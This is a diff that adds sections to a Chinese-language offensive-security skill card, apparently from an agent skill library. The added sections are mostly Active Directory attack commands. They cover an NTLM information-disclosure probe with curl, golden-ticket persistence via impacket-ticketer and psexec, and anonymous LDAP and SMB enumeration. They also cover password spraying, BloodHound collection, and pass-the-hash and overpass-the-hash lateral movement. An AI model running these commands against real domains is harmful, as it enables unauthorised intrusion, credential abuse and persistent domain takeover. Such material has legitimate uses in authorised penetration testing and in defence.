@@ -147,6 +147,82 @@ secretsdump.py -k -no-pass '<DC>.<DOM>'
 
 **判据**：`klist` 显示 `krbtgt/<DOM>@<DOM>` 且有效期等于 `-duration`；`psexec -k` 直接 SYSTEM。krbtgt 改密两次即全链失效——金票是最后一步，不是中途加速器。
 
+### 补充：hunt-ntlm-info 的可执行细节
+
+> 源卡 `hermes-skills/security/hunt-ntlm-info/SKILL.md`（18396 B）已并入本卡；以下是从该卡命令面提炼的可执行细节。
+
+**Payload & Detection Patterns**
+
+```bash
+# Most one-shot curl runs DON'T return Type-2 because the connection closes.
+# Use this as a quick probe to confirm NTLM is offered:
+curl --max-time 30 --connect-timeout 10 -sk -I -H "Authorization: NTLM TlRMTVNTUAABAAAAB4IIogAAAAAAAAAAAAAAAAAAAAAGAbEdAAAADw==" \
+  "https://target.example/_api/web/CurrentUser" 2>&1 | grep -i "WWW-Authenticate"
+```
+
+**Real Impact Examples**
+
+```bash
+NetBIOS Domain Name:    <CustomerName>
+NetBIOS Computer Name:  WIN-XXXXXXXXXXX
+DNS Domain Name:        customer.parent-corp.example
+DNS Computer Name:      WIN-XXXXXXXXXXX.customer.parent-corp.example
+DNS Tree Name:          customer.parent-corp.example
+Timestamp:              2026-05-13T15:55:37.922Z
+```
+
+**Attack Surface Signals**
+
+```bash
+WWW-Authenticate: NTLM
+WWW-Authenticate: Negotiate
+WWW-Authenticate: NTLM, Negotiate
+WWW-Authenticate: Negotiate, NTLM
+```
+
+### 补充：offensive-active-directory 的可执行细节
+
+> 源卡 `hermes-skills/security/offensive-active-directory/SKILL.md`（13847 B）已并入本卡；以下是从该卡命令面提炼的可执行细节。
+
+**Persistence**
+
+```bash
+# Requires krbtgt NT hash (from DCSync)
+impacket-ticketer -nthash <krbtgt-NT> -domain-sid S-1-5-21-... -domain corp.local Administrator
+KRB5CCNAME=Administrator.ccache impacket-psexec -k -no-pass dc.corp.local
+```
+
+**Engagement Cheatsheet**
+
+```bash
+# 1. Anonymous LDAP enum (no creds)
+ldapsearch -x -H ldap://dc -s base -b "" "(objectclass=*)"
+nxc ldap dc -u '' -p '' --users
+
+# 2. Null SMB session
+nxc smb dc -u '' -p '' --shares
+impacket-rpcclient -U '' dc -no-pass
+
+# 3. Password spray (low and slow)
+nxc smb dc -u users.txt -p 'Winter2025!' --continue-on-success
+
+# 4. Once authed: full enum + BloodHound
+bloodhound-python -d corp.local -u user -p pass -ns dc -c All --zip
+
+# 5. Identify attack path → execute → loot → persist
+```
+
+**Lateral Movement**
+
+```bash
+# PTH with NT hash
+nxc smb 10.0.0.0/24 -u admin -H <NThash> --local-auth
+impacket-psexec corp/admin@target -hashes :<NThash>
+
+# Overpass-the-Hash (NT hash → TGT, useful for Kerberos-only targets)
+Rubeus.exe asktgt /user:admin /rc4:<NThash> /ptt
+```
+
 ## 四、升级路径
 
 | 拿到什么 | 下一步 | 交给谁 |
